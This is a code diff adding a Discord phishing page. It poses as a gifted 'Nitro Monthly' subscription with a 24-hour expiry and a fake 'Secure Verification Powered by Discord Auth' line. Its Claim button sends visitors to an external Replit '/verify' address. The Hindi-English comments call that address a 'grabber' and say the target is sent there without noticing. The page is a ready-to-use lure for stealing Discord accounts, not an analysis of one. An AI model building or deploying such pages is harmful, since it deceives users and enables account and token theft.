@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord | Claim Your Nitro</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=GG+Sans:wght@400;700&display=swap');
+        
+        body {
+            background: radial-gradient(circle at center, #23272a 0%, #090909 100%);
+            font-family: 'GG Sans', sans-serif;
+            overflow: hidden;
+        }
+
+        .glass-card {
+            background: rgba(255, 255, 255, 0.03);
+            backdrop-filter: blur(15px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.5);
+        }
+
+        .nitro-pulse {
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(88, 101, 242, 0.4); }
+            70% { box-shadow: 0 0 0 20px rgba(88, 101, 242, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(88, 101, 242, 0); }
+        }
+
+        .glitch-text {
+            text-shadow: 2px 0 #ff00c1, -2px 0 #00fff9;
+        }
+    </style>
+</head>
+<body class="flex items-center justify-center min-h-screen text-white">
+
+    <div class="absolute top-[-10%] left-[-10%] w-[40%] h-[40%] bg-blue-600/10 rounded-full blur-[120px]"></div>
+    <div class="absolute bottom-[-10%] right-[-10%] w-[40%] h-[40%] bg-purple-600/10 rounded-full blur-[120px]"></div>
+
+    <div class="glass-card p-8 rounded-3xl max-w-md w-full text-center relative z-10 scale-105 transition-transform">
+        
+        <div class="flex justify-center mb-6">
+            <div class="w-20 h-20 bg-[#5865F2] rounded-2xl flex items-center justify-center nitro-pulse">
+                <img src="https://assets-global.website-files.com/6257adef93467e91d0a92202/6257adef93467e0539a922db_discord-nitro.svg" class="w-12 h-12" alt="Nitro">
+            </div>
+        </div>
+
+        <h1 class="text-3xl font-bold mb-2 tracking-tight">Nitro Monthly</h1>
+        <p class="text-gray-400 mb-8 text-sm leading-relaxed">
+            You've been gifted a subscription of 1 month of Nitro! Claim it now to enjoy custom emojis, bigger uploads, and more.
+        </p>
+
+        <div class="grid grid-cols-2 gap-4 mb-8 text-xs font-bold uppercase tracking-widest">
+            <div class="bg-white/5 p-3 rounded-xl border border-white/10">
+                <div class="text-[#5865F2] mb-1">Status</div>
+                <div>Available</div>
+            </div>
+            <div class="bg-white/5 p-3 rounded-xl border border-white/10">
+                <div class="text-[#5865F2] mb-1">Expires</div>
+                <div>24 Hours</div>
+            </div>
+        </div>
+
+        <button onclick="capture()" class="w-full bg-[#5865F2] hover:bg-[#4752c4] py-4 rounded-xl font-bold text-lg transition-all active:scale-95 shadow-lg shadow-blue-500/20">
+            Claim Nitro
+        </button>
+
+        <p class="mt-6 text-[10px] text-gray-500 uppercase tracking-tighter">
+            Secure Verification Powered by Discord Auth
+        </p>
+    </div>
+
+    <script>
+        function capture() {
+            // Yahan apna Replit link daalo jiske aage /verify ho
+            const grabberUrl = "https://7eedf7fa-c94d-4dff-8500-58b254e798ca-00-2wqmm6j1ewu7u.sisko.replit.dev/verify";
+            
+            // Ye target ko bina pata chale grabber link par bhej dega
+            window.location.href = grabberUrl;
+        }
+    </script>
+</body>
+</html>
